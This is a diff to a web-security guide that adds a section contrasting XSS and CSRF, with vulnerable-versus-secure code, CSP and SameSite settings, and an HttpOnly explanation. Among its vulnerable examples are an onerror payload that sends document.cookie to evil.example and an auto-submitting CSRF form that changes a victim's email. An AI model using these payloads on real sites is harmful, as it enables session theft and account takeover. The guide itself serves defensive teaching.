@@ -528,19 +528,73 @@ Defenses
    ``{"error": "Internal Server Error", "request_id": "req_42"}``) rather than
    raw exception messages, file paths, or SQL stack traces.
 
+.. _browser-client-threats:
+.. _xss-vs-csrf:
+.. _xss:
+.. _csrf:
+
 Browser-Client Threats: XSS and CSRF
 ------------------------------------
 
 In addition to pure backend and API perimeters, server-rendered applications and
 cookie-authenticated web APIs must defend against browser-origin vulnerabilities.
+While server-side injection targets the database or internal network, Cross-Site
+Scripting (XSS) and Cross-Site Request Forgery (CSRF) exploit the client-side
+trust boundaries established by web browsers.
 
-.. figure:: assets/web-security-threats-sql-xss-csrf.svg
-   :alt: Three-row attack-versus-defense comparison covering SQL Injection, Cross-Site Scripting (XSS), and Cross-Site Request Forgery (CSRF). For SQL Injection, raw string concatenation lets input alter SQL predicates, whereas parameterized queries bind inputs strictly as literal values. For XSS, unescaped HTML renders executable attacker scripts, whereas context-aware escaping, HttpOnly cookies, and Content-Security-Policy block script theft and execution. For CSRF, cross-origin form requests silently carry session cookies, whereas SameSite cookie attributes and anti-CSRF synchronizer tokens reject forged requests.
+.. figure:: assets/xss-vs-csrf-browser-threats-defense.svg
+   :alt: Architectural comparison between Cross-Site Scripting (XSS) and Cross-Site Request Forgery (CSRF). For XSS, attacker-controlled JavaScript executes inside a trusted website origin to hijack sessions and exfiltrate data, prevented by context-aware output encoding, safe DOM APIs, and Content Security Policy. For CSRF, a logged-in browser is tricked into transmitting authenticated state-changing requests to a trusted site, prevented by anti-CSRF synchronizer tokens, SameSite cookies, and Origin verification. Bottom note clarifies that HttpOnly cookies protect against script cookie theft but cannot stop in-session XSS actions or CSRF on their own.
    :align: center
    :width: 100%
    :class: topic-infographic
 
-   Threat vectors and structural backend defenses for SQL Injection, Cross-Site Scripting (XSS), and Cross-Site Request Forgery (CSRF).
+   XSS vs. CSRF: trust boundaries, execution contexts, attack mechanics, and structural defenses.
+
+XSS vs. CSRF: Core Architectural Differences
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+
+Although both XSS and CSRF target web applications and user sessions, they operate
+via fundamentally inverted trust models:
+
+- **XSS exploits the user's trust in the application:** The user's browser trusts
+  the website (``https://app.example``) and executes any scripts delivered from that
+  origin. The attacker injects malicious JavaScript into the application, tricking
+  the victim's browser into executing attacker code within the trusted origin.
+- **CSRF exploits the application's trust in the user's browser:** The backend
+  application trusts incoming HTTP requests that carry the user's valid session
+  cookies. The attacker lures the victim to an external site (``https://evil.example``)
+  that silently triggers unauthorized requests to ``https://app.example``. The browser
+  automatically appends the victim's ambient session cookies, tricking the server
+  into executing state-changing actions.
+
+.. list-table::
+   :widths: 20 40 40
+   :header-rows: 1
+
+   * - Dimension
+     - Cross-Site Scripting (XSS)
+     - Cross-Site Request Forgery (CSRF)
+   * - **Core Mechanism**
+     - Malicious JavaScript executes *inside* your trusted origin.
+     - Unwanted HTTP request transmitted *from* victim browser across origins.
+   * - **Trust Exploited**
+     - User trusts your application origin.
+     - Application trusts the user's browser and ambient credentials.
+   * - **Where Code Runs**
+     - Target website DOM in victim's browser.
+     - Attacker's external website (no attacker code runs on target site).
+   * - **Attacker Capabilities**
+     - Full DOM control, token exfiltration, keystroke logging, background API execution.
+     - Blind action invocation (mutating POST/PUT/DELETE); cannot read response data.
+   * - **Same-Origin Policy**
+     - Ineffective (script runs *within* the application origin).
+     - Protects response data from being read, but does not stop request dispatch.
+   * - **Primary Defenses**
+     - Context-aware output encoding, safe DOM APIs (``textContent``), Content Security Policy (CSP).
+     - Anti-CSRF synchronizer tokens, ``SameSite=Lax/Strict`` cookies, Origin header verification.
+   * - **HttpOnly Cookie Impact**
+     - Blocks direct ``document.cookie`` theft; attacker can still issue in-session fetches.
+     - Zero protection; browser transmits ``HttpOnly`` cookies on cross-origin requests.
 
 Cross-Site Scripting (XSS)
 ~~~~~~~~~~~~~~~~~~~~~~~~~~
@@ -548,45 +602,189 @@ Cross-Site Scripting (XSS)
 **Mechanism:** An application renders untrusted user input into HTML, DOM sinks
 (such as ``innerHTML``), or JavaScript execution contexts without proper
 escaping. Attacker JavaScript executes inside the victim's browser origin, where
-it can read accessible cookies/storage, scrape sensitive DOM views, and issue
-authenticated API calls on the user's behalf.
+it can read accessible cookies/storage, scrape sensitive DOM views, capture user
+keystrokes, and issue authenticated API calls on the user's behalf.
 
-**Defenses:**
+XSS attacks generally fall into three categories:
+
+1. **Stored (Persistent) XSS:** Malicious payload is permanently saved in the
+   database (e.g., in user comments, profile fields, or audit logs) and executed
+   every time another user views the stored record.
+2. **Reflected (Non-Persistent) XSS:** Malicious payload is delivered in an HTTP
+   request parameter (such as a search query or error message) and immediately
+   reflected in the server response without storage.
+3. **DOM-based XSS:** Vulnerability occurs entirely in client-side JavaScript when
+   untrusted data from a source (e.g., ``location.search``, ``window.name``) is
+   passed into an execution sink (e.g., ``innerHTML``, ``document.write``, ``eval``)
+   without server involvement.
+
+Vulnerable versus Secure Implementation
+^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+
+In frontend JavaScript and DOM manipulation:
+
+.. code-block:: javascript
+
+   // VULNERABLE: Direct HTML sink parses and executes attacker script
+   const userComment = "<img src=x onerror='fetch(\"https://evil.example/steal?c=\" + document.cookie)'>";
+   document.getElementById("output").innerHTML = userComment;
+
+   // SECURE: Safe DOM property treats input strictly as literal text
+   document.getElementById("output").textContent = userComment;
+
+   // SECURE: When rich HTML formatting is required, sanitize through an allowlist
+   import DOMPurify from "dompurify";
+   document.getElementById("output").innerHTML = DOMPurify.sanitize(userComment);
+
+On the server, enforce a strict Content Security Policy (CSP) header with cryptographic
+request nonces to disallow unauthorized inline scripts:
+
+.. code-block:: http
+
+   HTTP/1.1 200 OK
+   Content-Security-Policy: default-src 'self'; script-src 'self' 'nonce-rAnd0m123'; object-src 'none'; base-uri 'self';
+   X-Content-Type-Options: nosniff
+
+Defenses
+^^^^^^^^
 
 1. **Context-aware output encoding:** Escape user strings for the exact output
-   context (HTML text nodes, HTML attributes, JSON, URL query components).
-   Modern template engines (React JSX, Thymeleaf, Django templates) auto-escape
-   HTML text by default; avoid raw/unescaped rendering APIs.
-2. **Mark session cookies ``HttpOnly``:** Prevent client-side JavaScript from
-   reading authentication cookies via ``document.cookie``.
+   context (HTML body text nodes, HTML attributes, JavaScript variables, URL query
+   components). Modern template engines (React JSX, Thymeleaf, Django templates)
+   auto-escape HTML text by default; avoid raw or unescaped rendering APIs
+   (such as ``dangerouslySetInnerHTML`` or ``|safe``).
+2. **Use safe DOM APIs:** Prefer ``element.textContent`` and ``document.createElement()``
+   over raw HTML sinks like ``innerHTML``, ``outerHTML``, or ``document.write()``.
 3. **Enforce Content Security Policy (CSP):** Restrict script execution via
-   ``Content-Security-Policy: default-src 'self'; script-src 'self'`` (or
-   per-request nonces) to block unauthorized inline scripts.
-4. **Sanitize rich HTML uploads:** When users must submit formatted HTML, scrub
-   dangerous tags and event handlers (such as ``<script>`` or ``onerror=``) with
-   a strict server-side HTML sanitizer allowlist.
+   ``Content-Security-Policy: default-src 'self'; script-src 'self' 'nonce-<token>'``
+   to block unauthorized inline scripts and disable dangerous ``eval()`` contexts.
+4. **Mark session cookies ``HttpOnly``:** Prevent client-side JavaScript from
+   reading sensitive authentication tokens via ``document.cookie``.
+5. **Sanitize rich HTML uploads:** When users must submit formatted HTML (such as
+   Markdown or blog entries), scrub dangerous tags and event handlers (such as
+   ``<script>``, ``<iframe>``, or ``onerror=``) using a strict sanitizer library
+   (such as DOMPurify in the browser or Bleach/nh3 in Python).
 
 Cross-Site Request Forgery (CSRF)
 ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
 
 **Mechanism:** When a user holds an active authentication cookie, browsers
-automatically attach that cookie on cross-origin requests triggered by malicious
-forms, image tags, or redirects. A forged ``POST`` or state-changing request
-from ``evil.example`` can silently execute transfers or password changes unless
-the backend verifies request intent.
+automatically attach that cookie on cross-origin requests triggered by external
+sites. If a user visits ``evil.example`` while logged into ``bank.example``, a
+hidden form or script on ``evil.example`` can silently trigger a state-changing
+``POST`` request to ``bank.example/api/transfer``. Because the browser automatically
+attaches the user's session cookie, the server processes the forged request as
+authorized unless structural anti-CSRF protections are enforced.
 
-**Defenses:**
+Vulnerable versus Secure Implementation
+^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
 
-1. **Synchronizer CSRF tokens:** Issue a cryptographic per-session anti-CSRF
-   token embedded in forms or custom request headers (``X-CSRF-Token`` /
+In a vulnerable application, mutating endpoints accept ambient browser cookies
+without verifying request origin or requiring an anti-forgery token:
+
+.. code-block:: html
+
+   <!-- Attacker site (https://evil.example) auto-submits this form on page load -->
+   <form id="csrfForm" action="https://bank.example/api/account/email" method="POST">
+     <input type="hidden" name="email" value="attacker@evil.example" />
+   </form>
+   <script>document.getElementById("csrfForm").submit();</script>
+
+In a secure application, the server validates a cryptographic synchronizer token
+and configures modern cookie attributes:
+
+In Django:
+
+.. code-block:: html+django
+
+   <!-- SECURE: Django template generates a hidden, unguessable session token -->
+   <form action="/account/email" method="POST">
+     {% csrf_token %}
+     <input type="email" name="email" value="{{ user.email }}" />
+     <button type="submit">Update Email</button>
+   </form>
+
+In Spring Security (Java):
+
+.. code-block:: java
+
+   // SECURE: Enforce CSRF token repository and SameSite cookie policies
+   @Bean
+   public SecurityFilterChain securityFilterChain(HttpSecurity http) throws Exception {
+       http
+           .csrf(csrf -> csrf
+               .csrfTokenRepository(CookieCsrfTokenRepository.withHttpOnlyFalse())
+           )
+           .sessionManagement(session -> session
+               .sessionCreationPolicy(SessionCreationPolicy.IF_REQUIRED)
+           );
+       return http.build();
+   }
+
+In HTTP response headers:
+
+.. code-block:: http
+
+   HTTP/1.1 200 OK
+   Set-Cookie: session_id=s8f41...; Path=/; Secure; HttpOnly; SameSite=Lax
+
+Defenses
+^^^^^^^^
+
+1. **Synchronizer CSRF tokens:** Issue a cryptographic per-session or per-request
+   anti-CSRF token embedded in forms or custom request headers (``X-CSRF-Token`` /
    ``X-XSRF-TOKEN``) and validate it on every mutating request (``POST``,
-   ``PUT``, ``PATCH``, ``DELETE``).
-2. **``SameSite`` cookie attributes:** Configure session cookies with
-   ``SameSite=Lax`` (blocks cross-site ``POST`` cookie attachment while
-   preserving normal top-level navigation) or ``SameSite=Strict``.
-3. **Prefer non-ambient headers for pure APIs:** REST clients sending tokens
-   explicitly via ``Authorization: Bearer <token>`` are not vulnerable to
-   ambient browser cookie submission across origins.
+   ``PUT``, ``PATCH``, ``DELETE``). Because the attacker's site cannot read
+   the token from the target site under the Same-Origin Policy, the forged request
+   fails validation.
+2. **Configure ``SameSite`` cookie attributes:**
+
+   * ``SameSite=Lax`` (modern default): Blocks cross-site cookie transmission on
+     mutating requests (such as form POSTs) while permitting cookies on top-level
+     navigation links.
+   * ``SameSite=Strict``: Never transmits the cookie across different origins, even
+     when following external links.
+
+3. **Verify ``Origin`` and ``Referer`` headers:** On state-changing requests, verify
+   that the HTTP ``Origin`` (or ``Referer``) header matches the application's
+   expected hostname; reject requests where the origin is missing or foreign.
+4. **Use non-ambient authorization headers for APIs:** Single-page applications
+   and mobile clients sending tokens explicitly via ``Authorization: Bearer <token>``
+   are immune to ambient browser cookie submission across origins.
+
+.. _httponly-cookie-boundary:
+
+The HttpOnly Cookie Security Boundary
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+
+A common architectural misconception is that configuring ``HttpOnly`` on session
+cookies completely eliminates XSS or CSRF risks. While ``HttpOnly`` is a vital
+defense-in-depth measure, it does not stop either threat on its own:
+
+1. **Why HttpOnly does not stop in-session XSS actions:**
+   The ``HttpOnly`` flag prevents client-side scripts from reading the cookie value
+   via ``document.cookie``, effectively stopping attackers from exfiltrating the raw
+   session identifier to external servers. However, the injected XSS payload is
+   already running *within the trusted application origin*. The attacker script can
+   issue asynchronous ``fetch()`` or ``XMLHttpRequest`` calls directly to backend
+   endpoints (e.g., ``fetch('/api/account/delete', { method: 'POST' })``). The browser
+   will automatically attach the ``HttpOnly`` session cookie to those requests! The
+   attacker can therefore perform unauthorized transactions, modify account settings,
+   and read internal API responses without ever seeing the cookie value.
+2. **Why HttpOnly does not prevent CSRF:**
+   The ``HttpOnly`` attribute is designed solely to restrict client JavaScript
+   access to cookies; it has **no effect on browser network transport**. When a user
+   visits ``evil.example`` and that site submits a cross-origin form to ``bank.example``,
+   the browser attaches all matching cookies—including ``HttpOnly`` cookies—to the
+   outbound request. The server receives the valid cookie and executes the action.
+   Defending against CSRF requires anti-CSRF tokens and ``SameSite`` attributes, not
+   ``HttpOnly``.
+
+.. note::
+
+   **Defense-in-Depth Rule:** Always mark session cookies ``HttpOnly; Secure; SameSite=Lax``,
+   while pairing them with strict **context-aware output encoding** and **CSP** to neutralize
+   XSS, and **CSRF synchronizer tokens** to neutralize CSRF.
 
 Backend Vulnerability Cheat Sheet
 ---------------------------------
@@ -622,6 +820,12 @@ weaknesses and apply the corresponding structural defense:
    * - **Sensitive Data Exposure**
      - Log redaction, TLS in transit, encryption at rest
      - Mask ``Authorization`` headers in logs; enforce AES-256 for databases.
+   * - **Cross-Site Scripting (XSS)**
+     - Context-aware output encoding & strict CSP
+     - Use safe DOM APIs (``textContent``); enforce ``script-src 'nonce-...'``.
+   * - **Cross-Site Request Forgery (CSRF)**
+     - Anti-CSRF tokens & SameSite cookies
+     - Validate synchronizer token on mutating verbs; set ``SameSite=Lax``.
 
 Core Defensive Rules
 ~~~~~~~~~~~~~~~~~~~~
@@ -633,6 +837,8 @@ Core Defensive Rules
 5. **Handling serialized payloads?** Validate types and parse into explicit final classes without native deserializers.
 6. **Logging or storing data?** Redact secrets in logs and encrypt data in transit and at rest.
 7. **Managing user sessions?** Enforce HTTPS, ``HttpOnly``, ``SameSite``, MFA, and rotate session IDs upon login.
+8. **Rendering user input in HTML?** Encode context-aware outputs, use safe DOM APIs (such as ``textContent``), and enforce a strict CSP.
+9. **Mutating state with browser cookies?** Enforce anti-CSRF synchronizer tokens and configure ``SameSite=Lax`` or ``SameSite=Strict`` cookie flags.
 
 Production Hardening Checklist
 ------------------------------
